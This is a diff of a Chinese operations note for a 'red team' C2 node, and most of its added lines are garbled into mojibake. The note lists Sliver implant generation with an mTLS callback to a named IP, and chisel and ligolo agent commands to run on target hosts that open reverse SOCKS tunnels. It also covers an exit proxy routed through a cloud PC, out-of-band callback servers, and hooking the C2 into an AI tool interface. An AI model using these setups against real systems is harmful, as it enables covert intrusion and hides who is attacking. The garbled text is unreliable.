@@ -1,78 +1,55 @@
-# Arsenal 节点（qingyun · 45.32.52.156）
-
-本节点已从旧业务（luban-bot / postgres / V2bX / nginx / 旧 frps）全面清空，改造为红队演练基础设施节点。
-旧数据备份在本地：`C:\Users\88903\Desktop\qingyun-backup-20261226\`（luban_sms.sql、qingyun-configs.tgz）。
-
-## 规格与登录
-
-| 项 | 值 |
+﻿# Arsenal 鑺傜偣锛坬ingyun 路 45.32.52.156锛?
+鏈妭鐐瑰凡浠庢棫涓氬姟锛坙uban-bot / postgres / V2bX / nginx / 鏃?frps锛夊叏闈㈡竻绌猴紝鏀归€犱负绾㈤槦婕旂粌鍩虹璁炬柦鑺傜偣銆?鏃ф暟鎹浠藉湪鏈湴锛歚C:\Users\88903\Desktop\qingyun-backup-20261226\`锛坙uban_sms.sql銆乹ingyun-configs.tgz锛夈€?
+## 瑙勬牸涓庣櫥褰?
+| 椤?| 鍊?|
 |---|---|
-| 主机 | `root@45.32.52.156:22`（hostname `qingyun`，Ubuntu 24.04，1C / 955MB / 30G） |
-| 登录 | `ssh -i ~/.ssh/id_ed25519 root@45.32.52.156`（已禁用密码登录） |
-| 凭证文件 | 服务器 `/opt/arsenal/CREDENTIALS.md`（600）；本地备份 `C:\Users\88903\Desktop\qingyun-backup-20261226\weapon\CREDENTIALS.md` |
+| 涓绘満 | `root@45.32.52.156:22`锛坔ostname `qingyun`锛孶buntu 24.04锛?C / 955MB / 30G锛?|
+| 鐧诲綍 | `ssh -i ~/.ssh/id_ed25519 root@45.32.52.156`锛堝凡绂佺敤瀵嗙爜鐧诲綍锛?|
+| 鍑瘉鏂囦欢 | 鏈嶅姟鍣?`/opt/arsenal/CREDENTIALS.md`锛?00锛夛紱鏈湴澶囦唤 `C:\Users\88903\Desktop\qingyun-backup-20261226\weapon\CREDENTIALS.md` |
 
-## 已部署服务（均为 systemd 开机自启）
+## 宸查儴缃叉湇鍔★紙鍧囦负 systemd 寮€鏈鸿嚜鍚級
 
-| systemd 服务 | 端口 | 说明 |
+| systemd 鏈嶅姟 | 绔彛 | 璇存槑 |
 |---|---|---|
-| `arsenal-frps` | 7000/tcp | frps 0.72.1，强 token + 强制 TLS；客户端示例见 CREDENTIALS.md |
-| `arsenal-chisel` | 8443/tcp | chisel 1.13.1，TLS + auth，开启 `--reverse --socks5`，支持 `R:1080:socks` 反向代理 |
-| `arsenal-sliver` | 8888/tcp、443/tcp | Sliver 1.7.9 C2（mTLS 监听 8888，HTTPS 监听 443），daemon 127.0.0.1:31337 |
-| `arsenal-ligolo` | 11601/tcp | Ligolo-ng 0.9.3 proxy（`-selfcert -daemon`） |
-| interactsh-server | 待启用 | 二进制 `/opt/arsenal/bin/interactsh-server`，需自有域名 NS 委派后启用（ufw 已放行 53/80） |
+| `arsenal-frps` | 7000/tcp | frps 0.72.1锛屽己 token + 寮哄埗 TLS锛涘鎴风绀轰緥瑙?CREDENTIALS.md |
+| `arsenal-chisel` | 8443/tcp | chisel 1.13.1锛孴LS + auth锛屽紑鍚?`--reverse --socks5`锛屾敮鎸?`R:1080:socks` 鍙嶅悜浠ｇ悊 |
+| `arsenal-sliver` | 8888/tcp銆?43/tcp | Sliver 1.7.9 C2锛坢TLS 鐩戝惉 8888锛孒TTPS 鐩戝惉 443锛夛紝daemon 127.0.0.1:31337 |
+| `arsenal-ligolo` | 11601/tcp | Ligolo-ng 0.9.3 proxy锛坄-selfcert -daemon`锛?|
+| interactsh-server | 寰呭惎鐢?| 浜岃繘鍒?`/opt/arsenal/bin/interactsh-server`锛岄渶鑷湁鍩熷悕 NS 濮旀淳鍚庡惎鐢紙ufw 宸叉斁琛?53/80锛?|
 
-二进制目录：`/opt/arsenal/bin/`（frps、chisel、sliver-server、sliver-client、ligolo-proxy、ligolo-agent、interactsh-server）。
-Sliver 数据与操作配置：`/root/.sliver`、`/opt/arsenal/sliver/mcp.cfg`、implants 输出目录 `/opt/arsenal/sliver/implants/`。
+浜岃繘鍒剁洰褰曪細`/opt/arsenal/bin/`锛坒rps銆乧hisel銆乻liver-server銆乻liver-client銆乴igolo-proxy銆乴igolo-agent銆乮nteractsh-server锛夈€?Sliver 鏁版嵁涓庢搷浣滈厤缃細`/root/.sliver`銆乣/opt/arsenal/sliver/mcp.cfg`銆乮mplants 杈撳嚭鐩綍 `/opt/arsenal/sliver/implants/`銆?
+## 闃茬伀澧欎笌娌欑
 
-## 防火墙与沙箱
-
-- ufw 默认拒绝入站，已放行：22、80、443、7000、8443、8888、11601/tcp 与 53/tcp+udp。
-- Instabox `work` 沙箱白名单已加入 `45.32.52.156/32`（`sudo /data/hexstrike/allow-target.sh list` 可见），已从 hexstrike 容器实测 443/7000/8443/8888/11601 全部连通。
-
-## 常用操作
+- ufw 榛樿鎷掔粷鍏ョ珯锛屽凡鏀捐锛?2銆?0銆?43銆?000銆?443銆?888銆?1601/tcp 涓?53/tcp+udp銆?- Instabox `work` 娌欑鐧藉悕鍗曞凡鍔犲叆 `45.32.52.156/32`锛坄sudo /data/hexstrike/allow-target.sh list` 鍙锛夛紝宸蹭粠 hexstrike 瀹瑰櫒瀹炴祴 443/7000/8443/8888/11601 鍏ㄩ儴杩為€氥€?
+## 甯哥敤鎿嶄綔
 
 ```bash
-# 服务状态
-systemctl status arsenal-frps arsenal-chisel arsenal-sliver arsenal-ligolo --no-pager
+# 鏈嶅姟鐘舵€?systemctl status arsenal-frps arsenal-chisel arsenal-sliver arsenal-ligolo --no-pager
 
-# Sliver 控制台（单条命令管道执行）
-printf 'jobs\n' | /opt/arsenal/bin/sliver-client --config /opt/arsenal/sliver/mcp.cfg console
+# Sliver 鎺у埗鍙帮紙鍗曟潯鍛戒护绠￠亾鎵ц锛?printf 'jobs\n' | /opt/arsenal/bin/sliver-client --config /opt/arsenal/sliver/mcp.cfg console
 
-# 生成 implant（注意：1G 内存机器编译会吃掉全部内存导致 OOM，
-# 建议在内存 >=2G 的机器用同一 mcp.cfg 连接 31337 后生成，或临时加 swap）
-printf 'generate --mtls 45.32.52.156:8888 --os linux --arch amd64 --save /opt/arsenal/sliver/implants/agent\n' \
+# 鐢熸垚 implant锛堟敞鎰忥細1G 鍐呭瓨鏈哄櫒缂栬瘧浼氬悆鎺夊叏閮ㄥ唴瀛樺鑷?OOM锛?# 寤鸿鍦ㄥ唴瀛?>=2G 鐨勬満鍣ㄧ敤鍚屼竴 mcp.cfg 杩炴帴 31337 鍚庣敓鎴愶紝鎴栦复鏃跺姞 swap锛?printf 'generate --mtls 45.32.52.156:8888 --os linux --arch amd64 --save /opt/arsenal/sliver/implants/agent\n' \
   | /opt/arsenal/bin/sliver-client --config /opt/arsenal/sliver/mcp.cfg console
 
-# Sliver MCP（供 DSH / grok 通过 stdio 调用）
-/opt/arsenal/bin/sliver-client --config /opt/arsenal/sliver/mcp.cfg mcp
+# Sliver MCP锛堜緵 DSH / grok 閫氳繃 stdio 璋冪敤锛?/opt/arsenal/bin/sliver-client --config /opt/arsenal/sliver/mcp.cfg mcp
 
-# chisel 客户端（在目标/跳板机上反向开 socks）
-chisel client -:<user>:<pass> --fingerprint <fp> https://45.32.52.156:8443 R:1080:socks
+# chisel 瀹㈡埛绔紙鍦ㄧ洰鏍?璺虫澘鏈轰笂鍙嶅悜寮€ socks锛?chisel client -:<user>:<pass> --fingerprint <fp> https://45.32.52.156:8443 R:1080:socks
 
-# ligolo agent（目标机）
-ligolo-agent -connect 45.32.52.156:11601 -ignore-cert
+# ligolo agent锛堢洰鏍囨満锛?ligolo-agent -connect 45.32.52.156:11601 -ignore-cert
 ```
 
-## 已验证能力（2026-12-26）
+## 宸查獙璇佽兘鍔涳紙2026-12-26锛?
+- **2G swap 宸插惎鐢?*锛歚/swapfile`锛坄/etc/fstab` 鎸佷箙鍖栵紝`vm.swappiness=30`锛夈€?- **Sliver implant 宸插疄娴嬫墦閫?*锛? 鏍?1G + swap 涓?`generate --mtls 45.32.52.156:8888 --os linux --arch amd64` 缂栬瘧绾?5 鍒?20 绉掞紝浜у嚭 `test-linux`锛?5MB锛屾湰鍦板浠?`...\weapon\test-linux`锛夈€?  鎶婅 implant 鎶曡繘 Instabox `work` 娌欑杩愯鍚庯紝Sliver 鎺у埗鍙版敹鍒?`CONFUSED_SCRAPER` 浼氳瘽锛坢tls锛屾潵婧?151.106.11.90锛岀姸鎬?ALIVE锛夛紝楠岃瘉瀹屾瘯宸叉竻鐞嗗苟鏉€鎺変細璇濄€?- **OOB 宸插彲鐢紙鍏叡 interactsh锛?*锛氭湇鍔″櫒瑁呬簡 `/opt/arsenal/bin/interactsh-client`锛岀敤 `-s oast.pro` 瀹炴祴 DNS+HTTP 鍥炶皟鍧囪兘鏀跺埌锛堟棩蹇楄褰曞埌鏉ユ簮 IP锛夈€傝嚜鏈夊煙鍚?OOB 寰?NS 濮旀淳锛歚actibot.net` NS 鍦?Cloudflare锛宍qy-quant.com` NS 鍦?julydns锛屽潎闇€闈㈡澘鏉冮檺娣诲姞 NS 璁板綍鍚庢墠鑳藉惎鍔?`interactsh-server`銆?- **implant 鐢熸垚娉ㄦ剰浜嬮」**锛氱紪璇戞湡闂村唴瀛樹細鎵撳埌 ~900M + 鐢?swap锛岃€楁椂 5 鍒嗛挓宸﹀彸锛涙湡闂村埆鍋氬叾瀹冮噸娲汇€俙test-linux` 鐢熸垚鍛戒护瑙佷笂鏂?console 绀轰緥锛堟浛鎹㈡枃浠跺悕鍗冲彲锛夈€?
+## 鍥藉唴浜戠數鑴?SOCKS 鍑哄彛锛堝凡鎵撻€氾級
 
-- **2G swap 已启用**：`/swapfile`（`/etc/fstab` 持久化，`vm.swappiness=30`）。
-- **Sliver implant 已实测打通**：1 核 1G + swap 下 `generate --mtls 45.32.52.156:8888 --os linux --arch amd64` 编译约 5 分 20 秒，产出 `test-linux`（15MB，本地备份 `...\weapon\test-linux`）。
-  把该 implant 投进 Instabox `work` 沙箱运行后，Sliver 控制台收到 `CONFUSED_SCRAPER` 会话（mtls，来源 151.106.11.90，状态 ALIVE），验证完毕已清理并杀掉会话。
-- **OOB 已可用（公共 interactsh）**：服务器装了 `/opt/arsenal/bin/interactsh-client`，用 `-s oast.pro` 实测 DNS+HTTP 回调均能收到（日志记录到来源 IP）。自有域名 OOB 待 NS 委派：`actibot.net` NS 在 Cloudflare，`qy-quant.com` NS 在 julydns，均需面板权限添加 NS 记录后才能启动 `interactsh-server`。
-- **implant 生成注意事项**：编译期间内存会打到 ~900M + 用 swap，耗时 5 分钟左右；期间别做其它重活。`test-linux` 生成命令见上方 console 示例（替换文件名即可）。
+- 浜戠數鑴?Windows 涓婅繍琛?`frpc.exe`锛坮egistry 鍒?frps `wuying-exit`/10808锛屾潵婧?IP 8.157.2.84锛岄樋閲屼簯娣卞湷锛夊拰 `chisel.exe client --tls-ca ca.crt https://45.32.52.156:8443 R:1080:socks`锛堜簯鐢佃剳涓婄殑鍖咃細`http://45.32.52.156/chisel-win.zip`锛岃В鍘嬪悗鍙屽嚮 `start-chisel.bat`锛?*榛戞涓嶈兘鍏?*锛夈€?- 鏈嶅姟绔?`arsenal-chisel` 鏀跺埌鍙嶅悜 SOCKS 鍚庣洃鍚?`127.0.0.1:1080`锛涙柊澧?systemd `arsenal-socks-exit`锛坄socat TCP-LISTEN:1081 -> 127.0.0.1:1080`锛寀fw 宸叉斁琛?1081/tcp锛夈€?- 鐢ㄦ硶锛歨exstrike 瀹瑰櫒 / 鏈満閮藉彲浠?  ```bash
+  curl --socks5-hostname 45.32.52.156:1081 http://ipinfo.io/json
+  # 鍑哄彛 IP: 8.157.2.84 (Shenzhen, Alibaba Cloud, CN)
+  ```
+- 浠ｇ悊缁?nmap/ffuf/httpx 绛夊伐鍏锋椂鐩存帴鐢?`--proxy socks5://45.32.52.156:1081`锛坔ttpx/ffuf/nuclei锛夋垨 `proxychains` 閰?`socks5 45.32.52.156 1081`銆?
+## 寰呭姙涓庢浛浠ｆ柟妗堬紙2026-12-26 鏇存柊锛?
+- **宸ュ叿闈㈤暅鍍?*锛欼nstabox 褰撳墠鏄?free 濂楅锛宍/data` 纾佺洏鍥哄畾 20G锛坄instabox resize --disk` 瀵?free 璁″垝鏃犳晥锛夛紝褰撳墠宸茬敤 17G/鍓?2.7G锛宍docker build` 鍐欏眰鎶?`no space left on device`銆傚凡鏀圭敤鏃犻渶閲嶅缓闀滃儚鐨勬柟妗堬細
+  - 鎶?`ligolo-proxy`銆乣ligolo-agent`銆乣interactsh-client` 瑁呰繘瀹夸富鏈烘寔涔呯洰褰?`/data/hexstrike-tools/bin`锛堝鍣ㄥ唴 `/opt/tools/bin`锛屽苟宸插湪杩愯涓殑瀹瑰櫒閲岃蒋閾惧埌 `/usr/local/bin`锛夈€?  - `scripts/run-hexstrike.sh` 宸插姞涓€琛岋細瀹瑰櫒鍚姩鍚庤嚜鍔ㄦ妸 `/opt/tools/bin/*` 杞摼杩?`/usr/local/bin`锛岄噸寤哄鍣ㄤ篃涓嶄涪銆?  - `docker/Dockerfile.arsenal` 淇濈暀锛岀瓑纾佺洏 >= 30G 鎴栧崌绾у椁愬悗鍐嶆瀯寤恒€?- **grok MCP 宸叉帴 Sliver**锛歚grok mcp add sliver -- ssh -i C:\Users\88903\.ssh\id_ed25519 ... root@45.32.52.156 "/opt/arsenal/bin/sliver-client --config /opt/arsenal/sliver/mcp.cfg mcp"`锛宍grok mcp doctor` 鏄剧ず sliver 鎻℃墜 OK銆佸彂鐜?11 涓伐鍏枫€?- **鑷湁鍩熷悕 OOB**锛氬湪 Cloudflare / julydns 闈㈡澘缁?`oob.<domain>` 娣诲姞 NS 鎸囧悜 45.32.52.156锛屽啀鍚姩 `interactsh-server -d oob.<domain> -ip 45.32.52.156 -t <token>`銆?- **浜戠數鑴戜腑杞?*锛氫簯鐢佃剳闇€鐢ㄦ柊 token 璧?frpc 杩炲洖 45.32.52.156:7000锛堝緟浣犲湪浜戠數鑴戜笂鎵ц锛夈€?
+## 宸茬煡闄愬埗
 
-## 待办与替代方案（2026-12-26 更新）
-
-- **工具面镜像**：Instabox 当前是 free 套餐，`/data` 磁盘固定 20G（`instabox resize --disk` 对 free 计划无效），当前已用 17G/剩 2.7G，`docker build` 写层报 `no space left on device`。已改用无需重建镜像的方案：
-  - 把 `ligolo-proxy`、`ligolo-agent`、`interactsh-client` 装进宿主机持久目录 `/data/hexstrike-tools/bin`（容器内 `/opt/tools/bin`，并已在运行中的容器里软链到 `/usr/local/bin`）。
-  - `scripts/run-hexstrike.sh` 已加一行：容器启动后自动把 `/opt/tools/bin/*` 软链进 `/usr/local/bin`，重建容器也不丢。
-  - `docker/Dockerfile.arsenal` 保留，等磁盘 >= 30G 或升级套餐后再构建。
-- **grok MCP 已接 Sliver**：`grok mcp add sliver -- ssh -i C:\Users\88903\.ssh\id_ed25519 ... root@45.32.52.156 "/opt/arsenal/bin/sliver-client --config /opt/arsenal/sliver/mcp.cfg mcp"`，`grok mcp doctor` 显示 sliver 握手 OK、发现 11 个工具。
-- **自有域名 OOB**：在 Cloudflare / julydns 面板给 `oob.<domain>` 添加 NS 指向 45.32.52.156，再启动 `interactsh-server -d oob.<domain> -ip 45.32.52.156 -t <token>`。
-- **云电脑中转**：云电脑需用新 token 起 frpc 连回 45.32.52.156:7000（待你在云电脑上执行）。
-
-## 已知限制
-
-- 1C1G：Sliver 服务空载仅 ~40MB；`generate` 需依赖 2G swap 且耗时 ~5 分钟。
-- 原 `frp.actibot.net` / 云电脑 `wuying-exit` 隧道已随旧 frps 配置清理；如需恢复，在云电脑用新版 frpc + 新 token 重连 45.32.52.156:7000。
-- interactsh-server 未启动：等自有域名 NS 委派后再启用（公共 `oast.pro` 已可作临时替代）。
+- 1C1G锛歋liver 鏈嶅姟绌鸿浇浠?~40MB锛沗generate` 闇€渚濊禆 2G swap 涓旇€楁椂 ~5 鍒嗛挓銆?- 鍘?`frp.actibot.net` / 浜戠數鑴?`wuying-exit` 闅ч亾宸查殢鏃?frps 閰嶇疆娓呯悊锛涘闇€鎭㈠锛屽湪浜戠數鑴戠敤鏂扮増 frpc + 鏂?token 閲嶈繛 45.32.52.156:7000銆?- interactsh-server 鏈惎鍔細绛夎嚜鏈夊煙鍚?NS 濮旀淳鍚庡啀鍚敤锛堝叕鍏?`oast.pro` 宸插彲浣滀复鏃舵浛浠ｏ級銆
